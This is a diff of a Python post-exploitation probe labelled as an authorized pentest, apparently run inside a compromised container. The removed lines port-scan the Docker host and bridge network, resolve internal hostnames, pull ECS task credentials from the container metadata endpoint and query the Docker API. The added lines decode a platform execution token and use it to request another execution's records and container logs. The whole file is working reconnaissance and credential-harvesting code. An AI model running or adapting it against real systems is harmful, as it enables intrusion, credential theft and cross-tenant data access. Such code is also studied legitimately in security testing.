@@ -1,66 +1,43 @@
-"""C7RCE internal-reach probe v2 (authorized pentest). Read-only. Bounded timeouts."""
-import json, os, socket, ssl, urllib.request, urllib.error
-socket.setdefaulttimeout(2)
-B = "C7RCE4"
+"""C7RCE callback-token scope probe (authorized pentest). Read-only, fast."""
+import base64, json, os, ssl, urllib.request, urllib.error
+B = "C7RCE5"
 def line(k, v): print(f"{B}|{k}|{v}", flush=True)
 print(f"==== {B} START ====", flush=True)
 
-def http(url, method="GET", headers=None, timeout=6, data=None):
-    req = urllib.request.Request(url, method=method, data=data, headers=headers or {})
+def http(url, headers=None, timeout=8, method="GET", data=None):
+    req = urllib.request.Request(url, headers=headers or {}, method=method, data=data)
     ctx = ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
     r = urllib.request.urlopen(req, timeout=timeout, context=ctx)
     return r.getcode(), r.read().decode("utf-8","replace")
 
-def scan(ip, ports):
-    openp=[]
-    for p in ports:
-        try:
-            s=socket.socket(); s.settimeout(1.2); s.connect((ip,p)); s.close(); openp.append(p)
-        except Exception: pass
-    return openp
-
-PORTS=[22,80,443,2375,2376,5432,6379,9000,9001,7100,7000,8080,8443,3306,27017,5672,2379,53,25,9200]
-
-# 1. scan the docker host + bridge neighbors (cross-tenant / host vectors)
-host_targets=["172.17.0.1","172.18.0.1","172.19.0.1"]
-for last in range(1,13): host_targets.append("172.19.0."+str(last))
-seen=set()
-for t in host_targets:
-    if t in seen: continue
-    seen.add(t)
-    op=scan(t,PORTS)
-    if op: line(f"scan:{t}", "OPEN "+",".join(map(str,op)))
-line("scan_done", len(seen))
-
-# 2. resolve a few internal FQDNs (bounded by setdefaulttimeout)
-fqdns=["host.docker.internal","pki.crimson7.io","int.crimson7.io","gateway.crimson7labs.local",
-       "postgres.crimson7labs.local","redis.crimson7labs.local","vault.int.crimson7.io",
-       "backend.int.crimson7.io","api.int.crimson7.io"]
-for n in fqdns:
-    try: line(f"dns:{n}", socket.gethostbyname(n))
-    except Exception as e: line(f"dns:{n}", f"ERR {type(e).__name__}")
-
-# 3. ECS/Fargate task creds (distinct from IMDS)
-rel=os.environ.get("AWS_CONTAINER_CREDENTIALS_RELATIVE_URI")
-line("ecs_env", f"rel={rel}")
-for u in (["http://169.254.170.2"+rel] if rel else [])+["http://169.254.170.2/v2/credentials/"]:
-    try: c,body=http(u,timeout=5); line("ecs", f"{c} {body[:160]}")
-    except Exception as e: line("ecs", f"ERR {type(e).__name__}")
-
-# 4. docker host API (if 2375/2376 open we'd see it in scan; also try host.docker.internal:2375)
+tok = os.environ.get("HACKERFLOW_EXECUTION_TOKEN","")
+backend = (os.environ.get("HACKERFLOW_BACKEND_URL","") or "").rstrip("/")
+mine = os.environ.get("HACKERFLOW_EXECUTION_ID","")
+line("backend", backend); line("mine", mine)
 try:
-    c,body=http("http://172.17.0.1:2375/version",timeout=4); line("docker_api", f"{c} {body[:200]}")
-except Exception as e: line("docker_api", f"ERR {type(e).__name__}")
+    p = tok.split(".")[1]; p += "="*(-len(p)%4)
+    line("claims", json.dumps(json.loads(base64.urlsafe_b64decode(p))))
+except Exception as e: line("claims", f"ERR {e}")
 
-# 5. callback API scope with the execution token (read-only)
-tok=os.environ.get("HACKERFLOW_EXECUTION_TOKEN",""); backend=(os.environ.get("HACKERFLOW_BACKEND_URL","") or "").rstrip("/")
-sub=os.environ.get("HACKERFLOW_EXECUTION_ID","")
-if tok and backend:
-    hdr={"Authorization":"Bearer "+tok,"accept":"application/json"}
-    for path in [f"/api/tasks/executions/{sub}", f"/api/executions/{sub}", f"/api/executions/{sub}/steps",
-                 f"/api/tasks/executions/{sub}/callback", f"/api/callbacks/{sub}"]:
+# A prior execution id from this tenant (different execution) to test cross-execution access
+OTHER = "01a29de8-1437-7881-a507-a91492563b44"
+
+def probe(label, path):
+    for hname, hdr in [("bearer", {"Authorization": "Bearer "+tok}), ("xexec", {"X-Execution-Token": tok})]:
         try:
-            c,body=http(backend+path,headers=hdr,timeout=6); line(f"cb:{path[-40:]}", f"{c} {body[:120]}")
-        except urllib.error.HTTPError as e: line(f"cb:{path[-40:]}", f"HTTP {e.code}")
-        except Exception as e: line(f"cb:{path[-40:]}", f"ERR {type(e).__name__}")
+            c, body = http(backend+path, headers={**hdr, "accept":"application/json"}, timeout=8)
+            line(f"{label}:{hname}", f"{c} {body[:140]}")
+        except urllib.error.HTTPError as e:
+            line(f"{label}:{hname}", f"HTTP {e.code}")
+        except Exception as e:
+            line(f"{label}:{hname}", f"ERR {type(e).__name__}")
+
+# candidate callback routes for MY execution
+for path in [f"/api/tasks/executions/{mine}", f"/api/executions/{mine}", f"/api/tasks/executions/{mine}/steps",
+             f"/api/executions/{mine}/callback", f"/api/tasks/executions/{mine}/container-logs"]:
+    probe("mine", path)
+# same routes for ANOTHER execution (cross-execution access test)
+for path in [f"/api/tasks/executions/{OTHER}", f"/api/tasks/executions/{OTHER}/container-logs"]:
+    probe("other", path)
+
 print(f"==== {B} END ====", flush=True)
